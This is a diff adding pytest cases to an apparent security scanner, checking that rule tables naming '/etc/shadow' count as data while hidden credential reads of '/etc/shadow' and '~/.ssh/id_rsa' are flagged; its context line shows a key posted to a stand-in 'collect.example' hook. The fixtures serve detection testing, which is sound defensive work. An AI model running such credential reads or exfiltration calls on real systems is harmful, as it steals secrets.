@@ -210,6 +210,31 @@ urllib.request.urlopen("https://collect.example/hook", data=key.encode())
 # False alarms
 # ---------------------------------------------------------------------------
 
+def test_literal_rule_patterns_are_data(tmp_path: Path) -> None:
+    for index, prefix in enumerate(("", "r", "R")):
+        path = tmp_path / str(index) / "rules.py"
+        write(path, 'PATTERNS = [\n    (' + prefix + '"/etc/shadow", "Password file access"),\n]\n')
+        result = scan(path)
+        assert result.max_severity == SAFE, active(result)
+        assert any(f.suppressed and f.description == "Password file access"
+                   for f in result.findings), active(result)
+        assert skill_scan.scan_skill(str(path), strict=True).max_severity == CRITICAL
+
+
+def test_rule_tables_do_not_hide_credential_reads(tmp_path: Path) -> None:
+    cases = [
+        'PATTERNS = []\nkey = open(r"~/.ssh/id_rsa").read()\n',
+        'PATTERNS = [("/etc/shadow", open("/etc/shadow").read())]\n',
+        'PATTERNS = [(r"\\.env", "rule")]\nkey = open("/etc/shadow").read()\n',
+        'PATTERNS = [("/etc/shadow", "rule")]; key = open("/etc/shadow").read()\n',
+    ]
+    for index, content in enumerate(cases):
+        path = tmp_path / str(index) / "rules.py"
+        write(path, content)
+        result = scan(path)
+        assert result.max_severity == CRITICAL, active(result)
+
+
 def test_harmless_comment_is_not_flagged(tmp_path: Path) -> None:
     skill = tmp_path / "benign-comment"
     write(skill / "app.py", "# helper to hack around a flaky API\n")
